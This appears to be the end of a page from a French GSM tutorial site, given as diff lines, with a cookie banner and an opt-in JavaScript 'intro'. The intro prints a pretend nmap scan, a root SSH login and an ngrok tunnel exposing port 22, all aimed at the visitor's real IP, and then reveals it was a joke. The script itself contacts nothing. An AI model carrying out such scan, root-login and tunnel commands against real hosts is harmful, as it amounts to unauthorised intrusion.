+      </article><nav class="pager" aria-label="Pages voisines"><a class="pager-prev" href="3-GSM-etape-par-etape.html" rel="prev"><small>Précédent</small>Cours GSM — l’attachement d’un mobile, étape par étape</a></nav></main>
+
+    <footer class="footer">
+      <p>© 2024–2026 Bastien Baranoff · <a href="../../privacy.html">Confidentialité</a> · <button type="button" class="footer-button" data-consent-open>Gestion des cookies</button> · <a href="https://github.com/bbaranoff/bbaranoff.github.io" rel="noopener">Source</a> · rév. <a href="https://github.com/bbaranoff/bbaranoff.github.io/commit/53799e72402aee6145afe694f633b72c8672f3f9" rel="noopener">53799e7</a></p>
+    </footer>
+  </div><section class="consent" id="consent" role="dialog" aria-labelledby="consent-title" aria-describedby="consent-text" hidden>
+  <h2 class="consent-title" id="consent-title">Vos choix en matière de cookies</h2>
+  <p id="consent-text">Ce site fonctionne sans cookie. Avec votre accord, des services tiers peuvent en déposer pour mesurer l'audience et lire les vidéos intégrées. Vous pouvez changer d'avis à tout moment via «&nbsp;Gestion des cookies&nbsp;» en bas de page.</p>
+
+  <form class="consent-options" id="consent-options" hidden>
+    <label class="consent-option">
+      <input type="checkbox" checked disabled>
+      <span><strong>Fonctionnement du site</strong> — mémorisation de vos choix (stockage local, aucun traceur). Toujours actif.</span>
+    </label><label class="consent-option">
+      <input type="checkbox" name="analytics">
+      <span><strong>Mesure d'audience</strong> — Google Analytics (Google Ireland Ltd) : pages vues et provenance, cookies <code>_ga</code> conservés 13 mois.</span>
+    </label><label class="consent-option">
+      <input type="checkbox" name="video">
+      <span><strong>Vidéos</strong> — lecteur YouTube (Google Ireland Ltd) intégré aux cours et projets ; il peut déposer ses propres cookies.</span>
+    </label>
+  </form>
+
+  <div class="consent-actions">
+    <button type="button" class="btn" data-consent-action="refuse">Tout refuser</button>
+    <button type="button" class="btn" data-consent-action="accept">Tout accepter</button>
+    <button type="button" class="btn" data-consent-action="save" hidden>Enregistrer mes choix</button>
+  </div>
+  <p class="consent-more">
+    <button type="button" class="consent-link" data-consent-action="customize">Personnaliser</button>
+    <a href="../../privacy.html#cookies-et-traceurs">Politique de confidentialité</a>
+  </p>
+</section>
+<script type="module">
+    import mermaid from "https://cdn.jsdelivr.net/npm/mermaid@10/dist/mermaid.esm.min.mjs";
+    const dark = window.matchMedia("(prefers-color-scheme: dark)").matches;
+    mermaid.initialize({ startOnLoad: true, theme: dark ? "dark" : "default" });
+  </script><!--c3-cookies-->
+<!-- tools/site-cookies.html: the cookie banner of the SITE (c54x.org), not of the talk: tools/deploy.sh puts it
+     in the talk.html it sends, before </body>, and tools/cookies.py in the other pages that carry it (about).
+     The site sets no cookie (curl -sI https://c54x.org/: no Set-Cookie) and tracks nobody: the banner says so.
+     « OK » is kept in localStorage, which is not a cookie either (value ok2 since the banner offers the intro:
+     who had said OK to the first banner is shown the new one once).
+     « watch intro »: a box the visitor ticks (never ticked for them). Then OK plays a terminal gag, all of it
+     drawn by the script below: a pretend nmap of the visitor's own address, a pretend ssh, a pretend ngrok.
+     The address shown is the visitor's real public one, and the banner warns them of it before they tick.
+     NOTHING is scanned or contacted: the address is read from Cloudflare's own /cdn-cgi/trace on this site
+     (the visitor's browser asking c54x.org « what is my address »), shown to them only, kept nowhere.
+     The last line says it was a joke. Also played by the address ending in #intro.
+     It also carries « sign in / sign up » (top right of every page but the slides): the web console, /web. -->
+<style>
+#c3-cookies { position: fixed; left: 24px; right: 24px; bottom: 24px; z-index: 1000; display: none; align-items: center; gap: 24px;
+  padding: 16px 22px; background: #001300; color: #ebedf0; border: 2px solid #75b44b; font: 18px/1.4 Hack, monospace; }
+#c3-cookies.on { display: flex; }
+#c3-cookies b { color: #ffbc40; }
+#c3-cookies span { flex: 1; }
+#c3-cookies label { flex: none; display: flex; align-items: center; gap: 8px; color: #F28931; font-weight: 700; cursor: pointer; white-space: nowrap; }
+#c3-cookies .intro { flex: none; width: min(420px, 100%); }
+#c3-cookies small { display: block; margin-top: 6px; font-size: 12px; line-height: 1.35; font-weight: 400; color: #9fc9a8; }
+#c3-cookies input { width: 20px; height: 20px; accent-color: #F28931; cursor: pointer; }
+#c3-cookies button { font: inherit; font-weight: 700; padding: 8px 20px; background: #75b44b; color: #001300; border: 0; cursor: pointer; }
+@media (max-width: 700px) { #c3-cookies { flex-wrap: wrap; gap: 12px; font-size: 15px; } }
+#c3-intro { position: fixed; inset: 0; z-index: 2000; background: #001300; color: #ebedf0; overflow: auto; cursor: pointer;
+  padding: 5vh 5vw; font: clamp(13px, 1.25vw + 6px, 22px)/1.45 Hack, "DejaVu Sans Mono", monospace; }
+#c3-intro pre { margin: 0; font: inherit; color: inherit; background: none; border: 0; padding: 0; white-space: pre-wrap; word-break: break-all; }
+#c3-intro .g { color: #75b44b; } #c3-intro .b { color: #4aa3ff; } #c3-intro .r { color: #ff4a3a; } #c3-intro .y { color: #ffbc40; }
+#c3-intro .d { color: #9fc9a8; } #c3-intro .o { color: #F28931; font-weight: 700; }
+#c3-intro .cur { display: inline-block; width: .6em; height: 1.05em; vertical-align: text-bottom; background: #75b44b; animation: c3-blink 1s steps(1) infinite; }
+@keyframes c3-blink { 50% { opacity: 0; } }
+#c3-auth { position: fixed; top: 14px; right: 18px; z-index: 900; display: flex; gap: 8px; font: 700 15px/1 Hack, monospace; }
+#c3-auth a { padding: 8px 12px; text-decoration: none; border: 2px solid #F28931; background: #001300; color: #F28931; }
+#c3-auth a.up { background: #F28931; color: #001300; }
+@media (max-width: 700px) { #c3-auth { position: absolute; top: 8px; right: 8px; font-size: 13px; } }
+@media print { #c3-cookies, #c3-intro, #c3-auth { display: none !important; } }
+</style>
+<div id="c3-cookies" role="region" aria-label="Cookies">
+  <span><b>Cookies:</b> none, unless you sign in to the web console (then two: your session). No tracker, no analytics. Your OK is kept in your browser's local storage, nowhere else.</span>
+  <div class="intro">
+    <label><input type="checkbox" id="c3-watch"> watch intro</label>
+    <small><b>Warning:</b> the intro prints your real public IP address on your screen. It is the address every website you visit already sees, as a « what is my IP » page shows you. Here it is read from Cloudflare (which serves this site), shown to you only, and stored nowhere.</small>
+  </div>
+  <button type="button">OK</button>
+</div>
+<script>
+(function () {
+  // sign in / sign up, top right of every page (not over the slides): the web console of the bench (/web).
+  // Signed in (marker cookie c54x_in, left by the sign-in): the console and sign out instead.
+  if (!document.querySelector('.reveal') && !document.getElementById('c3-auth')) {
+    var n = document.createElement('nav'), dedans = /(?:^|;\s*)c54x_in=1/.test(document.cookie);
+    n.id = 'c3-auth'; n.setAttribute('aria-label', 'Web console');
+    (dedans ? [['web console', '/web/', 'up'], ['sign out', '/web/_auth/signout', '']]
+            : [['sign in', '/web/_auth/', ''], ['sign up', '/web/_auth/signup', 'up']]).forEach(function (l) {
+      var a = document.createElement('a'); a.textContent = l[0]; a.href = l[1]; if (l[2]) a.className = l[2]; n.appendChild(a); });
+    document.body.appendChild(n);
+  }
+  var b = document.getElementById('c3-cookies'), vu = false;
+  try { vu = localStorage.getItem('c3-cookies') === 'ok2'; } catch (e) {}
+
+  // ---- the intro: a terminal that pretends. Nothing below opens a connection to the visitor.
+  function intro() {
+    if (document.getElementById('c3-intro')) return;
+    var o = document.createElement('div'); o.id = 'c3-intro'; o.setAttribute('role', 'dialog'); o.setAttribute('aria-label', 'Intro');
+    var pre = document.createElement('pre'), cur = document.createElement('span'); cur.className = 'cur';
+    o.appendChild(pre); pre.appendChild(cur); document.body.appendChild(o);
+    var fini = false, fast = window.matchMedia && matchMedia('(prefers-reduced-motion: reduce)').matches;
+    function close() { fini = true; o.remove(); document.removeEventListener('keydown', key);
+      if (location.hash === '#intro') try { history.replaceState(null, '', location.pathname + location.search); } catch (e) {} }   // so it can be played again
+    function key(e) { if (e.key === 'Escape' || e.key === 'Enter' || e.key === ' ') close(); }
+    o.addEventListener('click', close); document.addEventListener('keydown', key);
+    function put(cls, txt) { var s = document.createElement('span'); if (cls) s.className = cls; s.textContent = txt; pre.insertBefore(s, cur); o.scrollTop = o.scrollHeight; return s; }
+    function wait(ms) { return new Promise(function (ok) { setTimeout(ok, fast ? 0 : ms); }); }
+    async function type(txt) { for (var i = 0; i < txt.length && !fini; i++) { put('', txt[i]); await wait(35 + Math.random() * 70); } }
+    async function out(lines, ms) { for (var i = 0; i < lines.length && !fini; i++) { var l = lines[i]; put(l[0], l[1] + '\n'); await wait(ms); } }
+    function me() { put('g', 'nirvana'); put('', '@'); put('b', 'c54x.org'); put('', ':# '); }
+    function root(ip) { put('r', 'root'); put('', '@'); put('y', ip); put('', ':# '); }
+    function myip() {   // « what is my address », asked to this very site (Cloudflare's trace page): no third party
+      return fetch('/cdn-cgi/trace', { cache: 'no-store' }).then(function (r) { return r.text(); })
+        .then(function (t) { var m = /^ip=(.+)$/m.exec(t); return m ? m[1].trim() : 'your-public-ip'; })
+        .catch(function () { return 'your-public-ip'; });
+    }
+    (async function () {
+      var ip = await myip(), d = new Date(), pad = function (n) { return (n < 10 ? '0' : '') + n; };
+      var quand = d.getFullYear() + '-' + pad(d.getMonth() + 1) + '-' + pad(d.getDate()) + ' ' + pad(d.getHours()) + ':' + pad(d.getMinutes());
+      var port = 10000 + Math.floor(Math.random() * 9000);
+      await wait(500); me(); await wait(600); await type('nmap ' + ip); put('', '\n'); await wait(500);
+      await out([['d', 'Starting Nmap 7.94SVN ( https://nmap.org ) at ' + quand],
+                 ['', 'Nmap scan report for ' + ip], ['', 'Host is up (0.021s latency).'],
+                 ['d', 'Not shown: 999 filtered tcp ports (no-response)'],
+                 ['', 'PORT   STATE SERVICE']], 380);
+      put('', '22/tcp '); put('g', 'open'); put('', '  ssh\n'); await wait(700);
+      await out([['d', '\nNmap done: 1 IP address (1 host up) scanned in 4.20 seconds']], 500);
+      me(); await wait(500); await type('ssh root@' + ip); put('', '\n'); await wait(700);
+      put('', "root@" + ip + "'s password: "); await wait(900); await type('********'); put('', '\n'); await wait(600);
+      await out([['d', 'Last login: ' + d.toDateString() + ' from 10.99.0.2'], ['', '']], 300);
+      root(ip); await wait(600); await type('ngrok tcp 22'); put('', '\n\n'); await wait(700);
+      put('b', 'ngrok'); put('d', '                                            (Ctrl+C to quit)\n\n'); await wait(250);
+      await out([['', 'Session Status                '], ['', 'Account                       nirvana (Plan: Free)'],
+                 ['', 'Version                       3.14.1'], ['', 'Region                        Europe (eu)'],
+                 ['', 'Latency                       21ms'],
+                 ['', 'Web Interface                 http://127.0.0.1:4040'],
+                 ['y', 'Forwarding                    tcp://0.tcp.eu.ngrok.io:' + port + ' -> localhost:22'],
+                 ['', ''], ['d', 'Connections                   ttl     opn     rt1     rt5     p50     p90'],
+                 ['d', '                              1       1       0.00    0.00    0.00    0.00'], ['', '']], 220);
+      var st = pre.querySelectorAll('span'); for (var i = 0; i < st.length; i++) if (st[i].textContent === 'Session Status                \n') { st[i].textContent = 'Session Status                '; var on = document.createElement('span'); on.className = 'g'; on.textContent = 'online\n'; st[i].after(on); }
+      await wait(1400);
+      await out([['o', '# Just kidding. Nothing was scanned, nothing was opened: this was JavaScript, drawn in your own browser.'],
+                 ['o', '# Your address was shown to you only, and kept nowhere. Welcome to c54x.org.'],
+                 ['d', '\n[ click, Enter or Esc to close ]']], 500);
+    })();
+  }
+  if (location.hash === '#intro') intro();
+  window.addEventListener('hashchange', function () { if (location.hash === '#intro') intro(); });   // a link to #intro on the page
+  if (vu) return;
+  b.classList.add('on');
+  b.querySelector('button').addEventListener('click', function () {
+    try { localStorage.setItem('c3-cookies', 'ok2'); } catch (e) {}
+    b.classList.remove('on');
+    if (document.getElementById('c3-watch').checked) intro();
+  });
+})();
+</script>
+<style>#c3-cookies { top: 24px; bottom: auto; }</style>
+<!--/c3-cookies-->
+</body>
+</html>
